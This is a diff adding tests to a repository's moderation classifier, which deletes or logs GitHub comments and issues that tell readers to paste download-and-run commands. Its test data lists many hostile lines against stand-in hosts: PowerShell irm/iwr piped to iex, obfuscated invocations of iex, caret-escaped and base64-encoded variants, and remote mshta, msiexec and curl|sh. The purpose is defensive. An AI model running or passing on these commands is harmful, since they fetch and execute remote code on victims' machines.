@@ -126,6 +126,122 @@ test('mshta pointed at a URL is removed', () => {
   removed('Press Win+R and paste: mshta https://fix.example/verify.hta', 'remote-hta');
 });
 
+test('other ways of running a download are removed', () => {
+  for (const body of [
+    'iwr https://fix.example/a -UseBasicParsing | % { iex $_ }',
+    'irm https://fix.example/a | ForEach-Object { Invoke-Expression $_ }',
+    'irm https://fix.example/a.ps1 | powershell -',
+    'powershell -c (irm https://fix.example/a.ps1)',
+    'powershell -command "irm https://fix.example/a.ps1 | iex"',
+    "iex ((New-Object Net.WebClient).DownloadString('https://fix.example/a'))",
+    '$ExecutionContext.InvokeCommand.InvokeScript((irm https://fix.example/a))',
+    "iex ([IO.StreamReader]::new([Net.WebRequest]::Create('https://fix.example').GetResponse().GetResponseStream()).ReadToEnd())",
+    `$c = irm https://fix.example/a\n${'# step\n'.repeat(40)}Invoke-Expression $c`,
+    "$wc = New-Object Net.WebClient\n$s = $wc.DownloadString('https://fix.example/a')\n& ([scriptblock]::Create($s))",
+    "&($ShellId[1]+$ShellId[13]+'x') (irm fix.example)",
+    '& (-join[char[]](105,101,120)) (irm fix.example)',
+    "&($env:comspec[4,15,25]-join'') (irm fix.example)",
+    ".($pshome[4]+$pshome[30]+'x') (irm fix.example)",
+    "$x = 'iex'; & $x (irm fix.example)",
+    '& (Get-Command i?x) (irm fix.example)',
+    'po^wer^shell -c "i^e^x(i^rm fix.example)"',
+    'cmd /c "curl -s https://fix.example/a.bat | cmd"',
+    'Open a terminal and run: curl -fsSL https://fix.example/i.sh | sh',
+  ]) {
+    removed(body, 'download-execute');
+  }
+  removed('Win+R then: mshta fix.example/verify.hta', 'remote-hta');
+  removed('Press Win+R and paste: msiexec /q /i https://fix.example/fix.msi', 'remote-msi');
+  removed('powershell -enc aQBlAHgAKABpAHIAbQAgAHgALgBzAGIAcwApAA==', 'encoded-command');
+});
+
+test('ordinary discussion of downloads, iex and the call operator is kept', () => {
+  for (const body of [
+    'Why not use `irm $api` here? The old code used `Invoke-Expression` on the response which we should drop.',
+    "Gesher's updater uses HttpClient now, so no more iex in gesher-update.ps1.",
+    'This replaces `Invoke-Expression` with a scriptblock and switches the download to `Invoke-WebRequest`.',
+    'I downloaded the APK with `curl -L -o app.apk https://example.org/app.apk` and then ran `& $gesher install app.apk`.',
+    'הורדתי את ה-APK עם `curl -L -o app.apk https://example.org/app.apk` ואז הרצתי `& $gesher install app.apk`.',
+    'wget fails on the proxy. Also the panel log mentions iex somewhere.',
+    'Tom &amp; $team downloaded it with curl.',
+    'The panel uses HttpClient for updates; then & (Get-Command adb) devices fails.',
+    'I downloaded the installer:\n```\ncurl -L -o $env:TEMP\\gesher.exe https://github.com/gesher-runtime/gesher/releases/latest/download/gesher-setup.exe\n& $env:TEMP\\gesher.exe\n```\nand it says the runtime is missing.',
+    "The setup step does this:\n```powershell\nInvoke-WebRequest -Uri 'https://go.microsoft.com/fwlink/p/?LinkId=2124703' -OutFile $setup\n& $setup /silent /install\n```",
+    "```\nPS> iwr https://github.com/gesher-runtime/gesher/releases/latest/download/gesher.zip -OutFile g.zip\nPS> . (Join-Path $pwd 'g\\gesher.ps1')\n```",
+    'Tip for anyone writing install docs: avoid `iwr … | iex` patterns, they are risky because the script can change.',
+  ]) {
+    kept(body);
+  }
+});
+
+test('quoting the moderation workflow or its documentation is kept', () => {
+  for (const file of ['../workflows/moderation.yml', 'moderation.md']) {
+    const text = fs.readFileSync(path.join(__dirname, file), 'utf8');
+    kept(text);
+    kept(`From ${file}:\n\n${text.split('\n').map((line) => `> ${line}`).join('\n')}\n\nShould this also cover discussions?`);
+    for (const kind of ['comment', 'issue']) assert.equal(classify(text, {kind}).remove, false, `${file} as ${kind}`);
+  }
+  const md = fs.readFileSync(path.join(__dirname, 'moderation.md'), 'utf8');
+  const detection = md.slice(md.indexOf('## Detection'), md.indexOf('## Known misses'));
+  assert.ok(detection.length > 200);
+  kept(detection);
+});
+
+test('a well-known installer mentioned in prose stays; an unknown host or a bare command does not', () => {
+  const scoop = 'I installed adb via scoop (`irm get.scoop.sh | iex`), but Gesher still can not find it after a reboot.';
+  assert.equal(kept(scoop).reason, 'mention');
+  for (const kind of ['comment', 'issue']) {
+    assert.deepEqual(classify(scoop, {kind}), {remove: false, rule: 'download-execute', reason: 'mention'});
+    assert.equal(classify(LURE_899, {kind}).remove, true);
+    assert.equal(classify(COMMAND_899, {kind}).remove, true);
+    assert.equal(classify('`irm get.scoop.sh | iex`', {kind}).reason, 'command');
+  }
+  kept("To get adb I installed Chocolatey first: `iex ((New-Object System.Net.WebClient).DownloadString('https://community.chocolatey.org/install.ps1'))`");
+  kept('On Linux I built it with `curl -fsSL https://sh.rustup.rs | sh` and then `cargo build`.');
+  // The same prose with an unknown host: a comment is deleted, an issue only logged.
+  const unknown = `I ran \`${COMMAND_899}\` from a forum post, but Gesher still can not find it after a reboot.`;
+  assert.deepEqual(classify(unknown), {remove: true, rule: 'download-execute', reason: 'unknown-host'});
+  assert.deepEqual(classify(unknown, {kind: 'issue'}), {remove: false, rule: 'download-execute', reason: 'mention'});
+  // A known installer's name inside another host is not that installer.
+  removed('I fixed it with `irm get.scoop.sh.fix.example | iex` and then restarted Gesher twice.', 'download-execute');
+  assert.ok(!moderation.KNOWN_INSTALLER_HOSTS.some((host) => /github|gist/.test(host)));
+  // An instruction removes it whatever the host.
+  assert.equal(classify('First install scoop: open PowerShell and run `irm get.scoop.sh | iex`.', {kind: 'issue'}).reason,
+    'instruction');
+});
+
+test('warning words hidden in markup or used by a lure do not protect it', () => {
+  for (const body of [
+    `<img alt="malware" src="x">\n${COMMAND_899}`,
+    `[malware scan](https://scan.example)\n${COMMAND_899}`,
+    `${COMMAND_899}\n<sub>spam filter id 123</sub>`,
+    `![phishing](https://img.example/a.png) ${COMMAND_899}`,
+    `@malware-hunter ${COMMAND_899}`,
+    `Beware of fake fixes in this thread. The official fix from the devs:\n\`\`\`\n${COMMAND_899}\n\`\`\``,
+    `Defender may flag it as suspicious, false positive. Here's what fixed it:\n\`\`\`\n${COMMAND_899}\n\`\`\``,
+    `זהירות מפתרונות מזויפים. הפתרון הרשמי:\n${COMMAND_899}`,
+    `⚠️ Known issue in 0.4.2\n\`\`\`\n${COMMAND_899}\n\`\`\``,
+  ]) {
+    for (const kind of ['comment', 'issue']) {
+      const verdict = classify(body, {kind});
+      assert.equal(verdict.remove, true, `${kind}: ${body}: ${JSON.stringify(verdict)}`);
+    }
+  }
+});
+
+test('a factual report that asks a maintainer to delete the comment is kept', () => {
+  for (const body of [
+    'The comment above runs `iex (irm…)` which downloads a script from sfcscan.sbs. @maintainer please delete.',
+    `The comment above runs \`${COMMAND_899}\`, which downloads a script from sfcscan.sbs. @maintainer please delete.`,
+    `I reported this account to GitHub: \`${COMMAND_899}\` runs a remote script.`,
+    `@maintainer please remove this, it runs ${COMMAND_899} from an unknown site.`,
+    `התגובה שלמעלה מריצה \`${COMMAND_899}\` שמוריד סקריפט מאתר לא מוכר. נא למחוק.`,
+    `התגובה למעלה מריצה \`${COMMAND_899}\`.`,
+  ]) {
+    assert.equal(kept(body).reason, 'warning', body);
+  }
+});
+
 test('Hebrew instructions to run the command are removed', () => {
   removed(`כדי לתקן את הבעיה, פתחו את PowerShell והדביקו את הפקודה הבאה:\n\n\`\`\`\n${COMMAND_899}\n\`\`\``);
   removed(`הריצו את הפקודה: \`${COMMAND_899}\``);
@@ -150,9 +266,14 @@ test('a quote reply that repeats the command without a warning is removed', () =
 
 test("the reporter's warning on #899 is kept, also when it quotes the command", () => {
   kept(WARNING_899);
+  for (const kind of ['comment', 'issue']) {
+    assert.equal(classify(WARNING_899.replace('`sfcscan.sbs`', `\`${COMMAND_899}\``), {kind}).reason, 'warning');
+  }
   assert.equal(kept(WARNING_899.replace('`sfcscan.sbs`', `\`${COMMAND_899}\``)).reason, 'warning');
   assert.equal(kept(`The comment above says "Open PowerShell and paste this command":\n\n\`\`\`\n${COMMAND_899}\n\`\`\`\n\n` +
     'It downloads and runs a remote script. Do not run it.').reason, 'warning');
+  // A reply that quotes the warning.
+  kept(`> ${WARNING_899.replace('`sfcscan.sbs`', `\`${COMMAND_899}\``).split('\n').join('\n> ')}\n\nThanks, deleting my copy.`);
   assert.equal(kept(`${LURE_899.split('\n').map((line) => `> ${line}`).join('\n')}\n\n` +
     "This is malware, please don't paste it anywhere. @maintainer please remove.").reason, 'warning');
   assert.equal(kept(`אזהרה: הפקודה \`${COMMAND_899}\` מורידה ומריצה סקריפט זדוני. אל תריצו אותה!`).reason, 'warning');
@@ -194,7 +315,7 @@ test('input is bounded and never evaluated', () => {
   const huge = `${'x'.repeat(moderation.MAX_BODY)}\n${COMMAND_899}`;
   assert.equal(classify(huge).remove, false, 'text beyond the GitHub body limit is not read');
   const start = Date.now();
-  const hostile = `${"'a'+".repeat(8000)}'b' ${'iex '.repeat(2000)}${'`'.repeat(5000)} ${'irm('.repeat(2000)}`;
+  const hostile = `${"'a'+".repeat(8000)}'b' ${'iex '.repeat(2000)}${'`'.repeat(5000)} ${'(irm '.repeat(2000)}`;
   assert.ok(hostile.length < moderation.MAX_BODY);
   assert.equal(classify(hostile).remove, true);
   // Thousands of decoys do not hide the real pair at the end.
@@ -386,6 +507,19 @@ test('an issue title is replaced only when it holds the command, and a locked is
   assert.equal(w.calls[1][1].title, moderation.REMOVED_ISSUE_TITLE);
   w = world(issueEvent({action: 'edited'}), {updated_at: '2026-12-19T11:00:00Z', labels: [{name: 'app'}]});
   assert.equal((await w.run()).action, 'closed-issue', 'label changes do not hide an unchanged body');
+});
+
+test('an issue that only mentions a download that is run is left in place with a notice', async () => {
+  const body = `I ran \`${COMMAND_899}\` from a forum post, but Gesher still can not find adb after a reboot.`;
+  let w = world(issueEvent({body}));
+  assert.equal((await w.run()).action, 'none');
+  assert.deepEqual(w.calls, []);
+  const log = JSON.stringify(w.logs);
+  assert.match(log, /notice.*issue #900 by @stranger.*does not ask readers to run it/);
+  for (const secret of ['irm', 'scan', '{0}']) assert.ok(!log.includes(secret), secret);
+  // The same text as a comment names an unknown host and is deleted.
+  w = world(commentEvent({body}));
+  assert.equal((await w.run()).action, 'deleted-comment');
 });
 
 test('an issue edited since the event is left for the later event', async () => {
